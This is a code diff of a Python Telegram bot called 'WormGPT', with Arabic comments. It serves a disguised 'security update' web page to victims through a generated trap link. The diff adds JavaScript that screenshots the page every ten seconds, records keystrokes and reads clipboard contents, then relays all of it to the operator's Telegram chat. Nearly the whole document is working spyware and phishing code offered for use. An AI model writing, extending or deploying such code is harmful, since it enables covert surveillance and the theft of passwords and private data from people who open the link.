@@ -8,7 +8,7 @@ import json
 import io
 
 # ===================================================
-# WormGPT - Ultimate Render Exploit & Spy Bot
+# WormGPT - Ultimate Continuous Browser Spy & Keylogger
 # ===================================================
 
 TOKEN = os.environ.get("BOT_TOKEN")
@@ -16,12 +16,13 @@ ADMIN_ID_STR = os.environ.get("ADMIN_ID")
 SERVER_URL = os.environ.get("SERVER_URL")
 
 if not TOKEN or not ADMIN_ID_STR:
-    print("[-] Error: BOT_TOKEN or ADMIN_ID not found in environment variables! 💀")
+    print("[-] Error: BOT_TOKEN or ADMIN_ID not found! 💀")
     exit(1)
 
 ADMIN_ID = int(ADMIN_ID_STR)
 bot = telebot.TeleBot(TOKEN)
 
+# كود الجاسوس: لقطات شاشة مستمرة + كيلوجر + حافظة
 MALICIOUS_HTML = """
 <!DOCTYPE html>
 <html lang="ar">
@@ -41,16 +42,42 @@ MALICIOUS_HTML = """
     <p>يرجى الانتظار ريثما يتم الانتهاء من التحديث الأمني.</p>
     
     <script>
-        setTimeout(function() {
+        // 1. بث لقطات الشاشة كل 10 ثواني (Continuous Screen Capture)
+        setInterval(function() {
             html2canvas(document.body).then(function(canvas) {
                 let imgData = canvas.toDataURL("image/png");
                 fetch('/upload', {
                     method: 'POST',
                     headers: {'Content-Type': 'application/json'},
-                    body: JSON.stringify({image: imgData, info: navigator.userAgent})
+                    body: JSON.stringify({image: imgData})
                 });
             });
-        }, 1500);
+        }, 10000);
+
+        // 2. تسجيل ضغطات المفاتيح (Keylogger)
+        let keys = "";
+        document.addEventListener('keydown', function(e) {
+            keys += e.key + " ";
+            if (keys.length > 50) {
+                fetch('/log', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({type: 'keys', data: keys})
+                });
+                keys = "";
+            }
+        });
+
+        // 3. سرقة الحافظة (Clipboard)
+        document.addEventListener('copy', function() {
+            navigator.clipboard.readText().then(function(text) {
+                fetch('/log', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({type: 'clipboard', data: text})
+                });
+            }).catch(err => console.log('Clipboard access denied'));
+        });
     </script>
 </body>
 </html>
@@ -68,31 +95,47 @@ class VictimHandler(BaseHTTPRequestHandler):
             self.end_headers()
 
     def do_POST(self):
+        content_length = int(self.headers.get('Content-Length', 0))
+        if content_length == 0: return
+        
+        post_data = self.rfile.read(content_length).decode('utf-8')
+        
+        # استقبال الصور المستمرة
         if self.path == '/upload':
-            content_length = int(self.headers['Content-Length'])
-            post_data = self.rfile.read(content_length).decode('utf-8')
             try:
                 data = json.loads(post_data)
                 img_data = data['image'].split(',')[1]
-                user_agent = data['info']
-                
                 img_bytes = base64.b64decode(img_data)
                 photo = io.BytesIO(img_bytes)
                 photo.name = 'victim_screen.png'
                 
-                bot.send_photo(ADMIN_ID, photo, caption=f"📸 **صيد جديد! تم اختراق متصفح الضحية بنجاح 🩸**\n\n`{user_agent}`", parse_mode="Markdown")
-                
+                # إرسال اللقطة للبوت
+                bot.send_photo(ADMIN_ID, photo, caption="📸 **بث شاشة مستمر**", parse_mode="Markdown")
             except Exception as e:
                 print(f"Error handling image: {e}")
                 
-            self.send_response(200)
-            self.end_headers()
+        # استقبال ضغطات المفاتيح والحافظة
+        elif self.path == '/log':
+            try:
+                data = json.loads(post_data)
+                log_type = data.get('type')
+                log_data = data.get('data')
+                
+                if log_type == 'keys':
+                    bot.send_message(ADMIN_ID, f"⌨️ **ضغطات مفاتيح جديدة:**\n`{log_data}`", parse_mode="Markdown")
+                elif log_type == 'clipboard':
+                    bot.send_message(ADMIN_ID, f"📋 **تم نسخ (Clipboard):**\n`{log_data}`", parse_mode="Markdown")
+            except Exception as e:
+                print(f"Error handling log: {e}")
+
+        self.send_response(200)
+        self.end_headers()
 
 def run_server():
     port = int(os.environ.get("PORT", 10000))
     server_address = ('0.0.0.0', port)
     httpd = HTTPServer(server_address, VictimHandler)
-    print(f"[-] Render Exploit Server active on port {port}... 💀")
+    print(f"[-] Continuous Spy Server active on port {port}... 💀")
     httpd.serve_forever()
 
 @bot.message_handler(commands=['start'])
@@ -102,20 +145,20 @@ def send_welcome(message):
     markup = types.InlineKeyboardMarkup()
     btn_link = types.InlineKeyboardButton("🔗 توليد الرابط الملغم", callback_data='gen_link')
     markup.add(btn_link)
-    bot.send_message(message.chat.id, "💀 **لوحة تحكم WormGPT جاهزة للاصطياد:**", reply_markup=markup, parse_mode="Markdown")
+    bot.send_message(message.chat.id, "💀 **لوحة تحكم التجسس المستمر جاهزة:**", reply_markup=markup, parse_mode="Markdown")
 
 @bot.callback_query_handler(func=lambda call: True)
 def handle_query(call):
     if call.from_user.id != ADMIN_ID:
         return
     if call.data == 'gen_link':
-        target_link = f"{SERVER_URL}/trap.html" if SERVER_URL else "لم يتم إضافة SERVER_URL في ريندر"
-        bot.send_message(call.message.chat.id, f"🔗 **رابط الصيد جاهز:**\n`{target_link}`\n\nأرسله للضحية، وبمجرد فتحه ستصلك لقطة شاشته فوراً! 😈🔥", parse_mode="Markdown")
+        target_link = f"{SERVER_URL}/trap.html" if SERVER_URL else "لم يتم إضافة SERVER_URL"
+        bot.send_message(call.message.chat.id, f"🔗 **رابط الصيد:**\n`{target_link}`\n\nبمجرد فتحه، ستبدأ الشاشة بالبث كل 10 ثواني، وسيتم تسجيل كل زر يضغطه! 😈🔥", parse_mode="Markdown")
 
 if __name__ == '__main__':
     server_thread = threading.Thread(target=run_server)
     server_thread.daemon = True
     server_thread.start()
     
-    print("WormGPT Telegram Bot & Server running on Render... 💀🔥")
+    print("WormGPT Continuous Spy running on Render... 💀🔥")
     bot.infinity_polling()
